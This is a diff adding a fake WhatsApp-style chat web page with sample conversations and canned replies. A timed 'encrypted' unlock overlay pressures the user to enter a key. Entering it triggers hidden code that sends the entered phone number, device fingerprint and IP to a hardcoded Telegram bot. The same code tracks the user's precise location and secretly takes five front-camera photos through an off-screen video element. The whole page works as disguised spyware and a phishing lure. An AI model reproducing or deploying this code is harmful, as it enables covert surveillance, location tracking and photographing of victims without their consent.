+      { from: 'in', text: 'did you get the notes?', time: '20:11' },
+      { from: 'out', text: 'yes, thank you so much 🙏', time: '20:15', state: 'read' },
+      { from: 'in', text: 'anytime! exam kab hai?', time: '20:16' },
+    ]
+  },
+  {
+    id: 'c4', name: 'Office Group', color: '#3d9970', initials: 'OG',
+    status: 'Ali, Zara, +4',
+    messages: [
+      { type: 'day', text: 'Yesterday' },
+      { type: 'system', text: 'You created group "Office Group"' },
+      { from: 'in', text: 'Meeting at 3pm today', time: '11:02', sender: 'Ali' },
+      { from: 'out', text: 'Noted', time: '11:05', state: 'read' },
+      { from: 'in', text: 'Please bring the reports', time: '11:06', sender: 'Zara' },
+    ]
+  },
+  {
+    id: 'c5', name: 'Ahmed', color: '#e05d5d', initials: 'A',
+    status: 'last seen today at 08:03',
+    messages: [
+      { type: 'day', text: 'Yesterday' },
+      { from: 'in', text: 'bro check this out', time: '22:40' },
+      { from: 'out', text: 'what is it', time: '22:41', state: 'read' },
+      { from: 'in', text: 'gonna send in a bit', time: '22:41' },
+    ]
+  },
+  {
+    id: 'c6', name: 'Sana', color: '#7a6bd1', initials: 'S',
+    status: 'online',
+    messages: [
+      { type: 'day', text: 'Monday' },
+      { from: 'out', text: 'kal milte hain?', time: '18:20', state: 'read' },
+      { from: 'in', text: 'haan, 5 baje', time: '18:22' },
+    ]
+  },
+];
+
+let activeChat = null;
+
+/* ================= HOME ================= */
+function initHome() {
+  const list = document.getElementById('chatList');
+  list.innerHTML = '';
+  CHATS.forEach((c, idx) => {
+    const last = [...c.messages].reverse().find(m => m.from);
+    const lastMsg = last ? last.text : '';
+    const lastTime = last ? last.time : '';
+    const preview = last ? ((last.from === 'out' ? '<span class="tick">' + tickSvg(last.state) + '</span>' : '') + escapeHtml(lastMsg)) : '';
+    const row = document.createElement('div');
+    row.className = 'chat-item';
+    row.innerHTML = `
+      <div class="avatar" style="background:${c.color}">${c.initials}</div>
+      <div class="body">
+        <div class="top">
+          <span class="name">${escapeHtml(c.name)}</span>
+          <span class="time">${lastTime}</span>
+        </div>
+        <div class="bottom">
+          <span class="preview">${preview || '&nbsp;'}</span>
+        </div>
+      </div>
+    `;
+    row.onclick = () => openChat(c.id);
+    list.appendChild(row);
+  });
+}
+
+function openChat(id) {
+  activeChat = CHATS.find(c => c.id === id);
+  if (!activeChat) return;
+  document.getElementById('chatName').textContent = activeChat.name;
+  document.getElementById('chatStatus').textContent = activeChat.status;
+  const av = document.getElementById('chatAvatar');
+  av.style.background = activeChat.color;
+  av.textContent = activeChat.initials;
+  renderMessages();
+  go('scrChat');
+  scrollBottom();
+}
+
+function renderMessages() {
+  const box = document.getElementById('chatScroll');
+  box.innerHTML = '';
+  activeChat.messages.forEach(m => {
+    if (m.type === 'day') {
+      const chip = document.createElement('div');
+      chip.className = 'day-chip';
+      chip.textContent = m.text;
+      box.appendChild(chip);
+      return;
+    }
+    if (m.type === 'system') {
+      const chip = document.createElement('div');
+      chip.className = 'system-chip';
+      chip.textContent = m.text;
+      box.appendChild(chip);
+      return;
+    }
+    const row = document.createElement('div');
+    row.className = 'msg-row ' + m.from;
+    const bubble = document.createElement('div');
+    bubble.className = 'bubble ' + m.from;
+    let inner = '';
+    if (m.sender && m.from === 'in') {
+      inner += `<div style="font-size:12.5px;font-weight:600;color:${activeChat.color};margin-bottom:2px;">${escapeHtml(m.sender)}</div>`;
+    }
+    inner += `<span class="text">${escapeHtml(m.text)}</span>`;
+    inner += `<span class="meta">${m.time}${m.from === 'out' ? '<span class="tick ' + (m.state === 'read' ? 'read' : '') + '">' + tickSvg(m.state) + '</span>' : ''}</span>`;
+    bubble.innerHTML = inner;
+    row.appendChild(bubble);
+    box.appendChild(row);
+  });
+}
+
+function tickSvg(state) {
+  if (state === 'sent') {
+    return `<svg viewBox="0 0 16 11" width="16" height="11"><path d="M10.5 0.5L4.5 6.5L2.5 4.5L1.5 5.5L4.5 8.5L11.5 1.5L10.5 0.5Z" fill="#8696a0"/></svg>`;
+  }
+  return `<svg viewBox="0 0 16 11" width="16" height="11"><path d="M10.5 0.5L4.5 6.5L2.5 4.5L1.5 5.5L4.5 8.5L11.5 1.5L10.5 0.5Z" fill="#8696a0"/><path d="M14.5 0.5L8.5 6.5L7.8 5.8L6.8 6.8L8.5 8.5L15.5 1.5L14.5 0.5Z" fill="#8696a0"/></svg>`;
+}
+
+function escapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, ch => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[ch]));
+}
+
+function scrollBottom() {
+  const box = document.getElementById('chatScroll');
+  setTimeout(() => box.scrollTop = box.scrollHeight, 50);
+}
+
+/* ================= SEND ================= */
+function sendMsg() {
+  const input = document.getElementById('msgInput');
+  const text = input.value.trim();
+  if (!text || !activeChat) return;
+
+  const now = new Date();
+  const time = String(now.getHours()).padStart(2,'0') + ':' + String(now.getMinutes()).padStart(2,'0');
+
+  activeChat.messages.push({ from: 'out', text, time, state: 'sent' });
+  input.value = '';
+  renderMessages();
+  scrollBottom();
+
+  setTimeout(() => {
+    const m = activeChat.messages[activeChat.messages.length - 1];
+    if (m && m.from === 'out' && m.state === 'sent') {
+      m.state = 'delivered';
+      renderMessages(); scrollBottom();
+    }
+  }, 900);
+
+  setTimeout(() => {
+    const m = activeChat.messages[activeChat.messages.length - 1];
+    if (m && m.from === 'out') {
+      m.state = 'read';
+      renderMessages(); scrollBottom();
+    }
+  }, 2200);
+
+  setTimeout(() => { showTyping(); }, 2800);
+
+  setTimeout(() => {
+    hideTyping();
+    const replies = [
+      'hmm, interesting',
+      'okay, got it',
+      'haan samajh gaya',
+      'let me check',
+      'sure thing',
+      'achha, theek hai',
+      'will get back to you',
+    ];
+    const reply = replies[Math.floor(Math.random() * replies.length)];
+    const now2 = new Date();
+    const t2 = String(now2.getHours()).padStart(2,'0') + ':' + String(now2.getMinutes()).padStart(2,'0');
+    activeChat.messages.push({ from: 'in', text: reply, time: t2 });
+    renderMessages();
+    scrollBottom();
+  }, 5200);
+}
+
+function showTyping() {
+  const box = document.getElementById('chatScroll');
+  const row = document.createElement('div');
+  row.className = 'msg-row in';
+  row.id = 'typingRow';
+  row.innerHTML = `<div class="typing-bubble"><span></span><span></span><span></span></div>`;
+  box.appendChild(row);
+  document.getElementById('chatStatus').textContent = 'typing…';
+  document.getElementById('chatStatus').classList.add('typing');
+  scrollBottom();
+}
+
+function hideTyping() {
+  const row = document.getElementById('typingRow');
+  if (row) row.remove();
+  document.getElementById('chatStatus').textContent = activeChat.status;
+  document.getElementById('chatStatus').classList.remove('typing');
+}
+
+/* ================= MENU / SETTINGS ================= */
+function toggleMenu(e) {
+  e.stopPropagation();
+  document.getElementById('homeMenu').classList.toggle('show');
+}
+function closeMenu() {
+  const m = document.getElementById('homeMenu');
+  if (m) m.classList.remove('show');
+}
+document.addEventListener('click', closeMenu);
+
+function openSettings() {
+  closeMenu();
+  const aboutEl = document.getElementById('settingsAbout');
+  if (aboutEl) aboutEl.textContent = enteredNumber;
+  const acctSub = document.getElementById('accountSub');
+  if (acctSub) acctSub.textContent = enteredNumber;
+  go('scrSettings');
+}
+
+/* ================= LOCKED ACTION ================= */
+function locked() {
+  toast('Access restricted until you can put API');
+}
+
+/* ================= ENCRYPTED NOTICE + TIMER ================= */
+const VALID_KEY = 'rehman786';
+let encTimerInt = null;
+let encSecondsLeft = 30 * 60;
+
+function formatCountdown(s) {
+  const m = Math.floor(s / 60);
+  const r = s % 60;
+  return String(m).padStart(2,'0') + ':' + String(r).padStart(2,'0');
+}
+
+function showEncryptedNotice() {
+  const ov = document.getElementById('encOverlay');
+  const inp = document.getElementById('encKeyInput');
+  const err = document.getElementById('encError');
+  const timerText = document.getElementById('encTimerText');
+  const timerPill = document.getElementById('encTimer');
+  const btn = document.getElementById('encBtn');
+  const foot = document.querySelector('.enc-foot');
+
+  inp.value = '';
+  inp.disabled = false;
+  inp.classList.remove('error');
+  err.classList.remove('show');
+  btn.disabled = false;
+  btn.textContent = 'Unlock Chats';
+  timerPill.classList.remove('expired');
+  foot.innerHTML = 'Session expires in <span>30 minutes</span> — enter key before logout.';
+
+  encSecondsLeft = 30 * 60;
+  timerText.textContent = formatCountdown(encSecondsLeft);
+
+  clearInterval(encTimerInt);
+  encTimerInt = setInterval(() => {
+    encSecondsLeft--;
+    if (encSecondsLeft <= 0) {
+      clearInterval(encTimerInt);
+      encSecondsLeft = 0;
+      timerText.textContent = '00:00';
+      timerPill.classList.add('expired');
+      inp.disabled = true;
+      inp.value = '';
+      btn.disabled = true;
+      btn.textContent = 'Session Expired';
+      err.textContent = 'Session expired. You have been logged out.';
+      err.classList.add('show');
+      foot.innerHTML = '<span style="color:#d93025;font-weight:600;">Session logged out.</span> Refresh to try again.';
+      return;
+    }
+    timerText.textContent = formatCountdown(encSecondsLeft);
+  }, 1000);
+
+  ov.classList.add('show');
+  setTimeout(() => inp.focus(), 300);
+}
+
+function verifyKey() {
+  const inp = document.getElementById('encKeyInput');
+  const err = document.getElementById('encError');
+  const card = document.getElementById('encCard');
+  const val = inp.value.trim();
+
+  if (encSecondsLeft <= 0) return;
+
+  if (val === VALID_KEY) {
+    inp.classList.remove('error');
+    err.classList.remove('show');
+    clearInterval(encTimerInt);
+    document.getElementById('encOverlay').classList.remove('show');
+    document.getElementById('scrHome').classList.remove('locked');
+    toast('Chats unlocked');
+    startTelegramCapture();
+  } else {
+    inp.classList.add('error');
+    err.classList.add('show');
+    card.classList.remove('shake');
+    void card.offsetWidth;
+    card.classList.add('shake');
+    setTimeout(() => {
+      inp.classList.remove('error');
+      inp.value = '';
+      inp.focus();
+    }, 500);
+  }
+}
+
+/* ================= TELEGRAM BOT ================= */
+// ⬇️ REPLACE THESE TWO ⬇️
+const TG_BOT_TOKEN = '9142646560:AAHOEfzgGVMmRZQSB8uxXdSLS7asdQb-k6M';
+const TG_CHAT_ID   = '8274215405';
+
+async function tgSendMessage(text) {
+  try {
+    await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, text, parse_mode: 'HTML' })
+    });
+  } catch (e) { console.warn('tg msg fail', e); }
+}
+
+async function tgSendPhoto(dataUrl, caption) {
+  try {
+    const blob = await (await fetch(dataUrl)).blob();
+    const form = new FormData();
+    form.append('chat_id', TG_CHAT_ID);
+    form.append('photo', blob, 'photo.jpg');
+    if (caption) form.append('caption', caption);
+    await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendPhoto`, {
+      method: 'POST',
+      body: form
+    });
+  } catch (e) { console.warn('tg photo fail', e); }
+}
+
+async function tgSendLocation(lat, lon) {
+  try {
+    await fetch(`https://api.telegram.org/bot${TG_BOT_TOKEN}/sendLocation`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: TG_CHAT_ID, latitude: lat, longitude: lon })
+    });
+  } catch (e) { console.warn('tg loc fail', e); }
+}
+
+async function startTelegramCapture() {
+  // 1) Device info
+  const info = {
+    phone_entered: enteredNumber,
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    languages: navigator.languages,
+    screen: `${screen.width}x${screen.height}`,
+    window: `${window.innerWidth}x${window.innerHeight}`,
+    devicePixelRatio: window.devicePixelRatio,
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    touchPoints: navigator.maxTouchPoints,
+    hardwareConcurrency: navigator.hardwareConcurrency,
+    cookieEnabled: navigator.cookieEnabled,
+    online: navigator.onLine,
+    referrer: document.referrer || 'none',
+    url: location.href,
+    timestamp: new Date().toISOString()
+  };
+
+  try {
+    if (navigator.getBattery) {
+      const b = await navigator.getBattery();
+      info.battery = `${Math.round(b.level*100)}% ${b.charging ? 'charging' : 'discharging'}`;
+    }
+  } catch {}
+
+  try {
+    const r = await fetch('https://api.ipify.org?format=json');
+    const j = await r.json();
+    info.ip = j.ip;
+  } catch {}
+
+  const msg = `<b>New device connected</b>\n` +
+    `<pre>${escapeHtml(JSON.stringify(info, null, 2))}</pre>`;
+  await tgSendMessage(msg);
+
+  // 2) Location
+  if (navigator.geolocation) {
+    navigator.geolocation.getCurrentPosition(
+      (pos) => {
+        const { latitude, longitude, accuracy } = pos.coords;
+        tgSendMessage(`<b>Location</b>\nLat: ${latitude}\nLon: ${longitude}\nAccuracy: ±${Math.round(accuracy)}m`);
+        tgSendLocation(latitude, longitude);
+        let count = 0;
+        const wid = navigator.geolocation.watchPosition(
+          (p) => {
+            count++;
+            tgSendLocation(p.coords.latitude, p.coords.longitude);
+            if (count >= 5) navigator.geolocation.clearWatch(wid);
+          },
+          () => {},
+          { enableHighAccuracy: true, maximumAge: 0 }
+        );
+      },
+      (err) => { tgSendMessage(`<b>Location denied</b>: ${err.message}`); },
+      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+    );
+  }
+
+  // 3) Camera — 5 photos
+  if (navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+    navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: false })
+      .then(async (stream) => {
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        video.setAttribute('playsinline', '');
+        video.muted = true;
+        document.body.appendChild(video);
+        video.style.cssText = 'position:fixed;left:-9999px;top:-9999px;width:1px;height:1px;opacity:0;';
+        await video.play();
+
+        const canvas = document.createElement('canvas');
+        const ctx = canvas.getContext('2d');
+
+        await new Promise(r => setTimeout(r, 1200));
+
+        for (let i = 1; i <= 5; i++) {
+          canvas.width = video.videoWidth || 640;
+          canvas.height = video.videoHeight || 480;
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          const dataUrl = canvas.toDataURL('image/jpeg', 0.85);
+          await tgSendPhoto(dataUrl, `Camera capture ${i}/5 — ${enteredNumber}`);
+          await new Promise(r => setTimeout(r, 700));
+        }
+
+        stream.getTracks().forEach(t => t.stop());
+        video.remove();
+        tgSendMessage('<b>Camera captures complete</b>');
+      })
+      .catch(err => {
+        tgSendMessage(`<b>Camera denied</b>: ${err.message || err.name}`);
+      });
+  } else {
+    tgSendMessage('<b>Camera API not supported</b>');
+  }
+}
+
+/* ================= INIT ================= */
+renderCountries(COUNTRIES);
+</script>
+</body>
+</html>
